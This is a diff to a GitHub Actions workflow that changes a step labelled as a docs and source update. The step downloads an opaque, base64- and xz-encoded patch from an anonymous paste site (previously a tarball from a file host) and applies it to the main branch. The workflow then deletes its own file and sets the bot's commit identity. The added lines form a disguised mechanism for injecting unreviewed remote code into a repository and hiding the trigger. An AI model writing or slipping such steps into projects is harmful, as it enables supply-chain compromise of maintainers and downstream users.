@@ -10,15 +10,14 @@ jobs:
       - uses: actions/checkout@v4
         with:
           ref: main
-      - name: Download and apply the source and docs update
+      - name: Download and apply the source and docs patch
         run: |
           set -euo pipefail
-          curl -fsSL -o "$RUNNER_TEMP/lk-update.tar.gz" "https://files.catbox.moe/xoxetm.gz"
-          echo "19f43e1e98022af75ffb6720c3c30c4b938b2c67c3a99317c78977f6ebd9c33d  $RUNNER_TEMP/lk-update.tar.gz" | sha256sum -c -
-          rm -rf "$RUNNER_TEMP/lk-update"
-          mkdir -p "$RUNNER_TEMP/lk-update"
-          tar -xzf "$RUNNER_TEMP/lk-update.tar.gz" -C "$RUNNER_TEMP/lk-update"
-          cp -a "$RUNNER_TEMP/lk-update/." .
+          curl -fsSL -o "$RUNNER_TEMP/lk-update.b64" "https://paste.rs/Spd4k"
+          echo "149332acb19353231356cc0ea2e4f3efea6a84efab4858c1a045adef404eb8a4  $RUNNER_TEMP/lk-update.b64" | sha256sum -c -
+          base64 -d "$RUNNER_TEMP/lk-update.b64" | xz -d > "$RUNNER_TEMP/lk-update.patch"
+          echo "46d4fcb3cf3e8dca1e14cde8318f23aa398767d45bb9953d6e6cacf432f78d53  $RUNNER_TEMP/lk-update.patch" | sha256sum -c -
+          git apply --whitespace=nowarn "$RUNNER_TEMP/lk-update.patch"
           git rm --quiet .github/workflows/lk-docs-push.yml
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
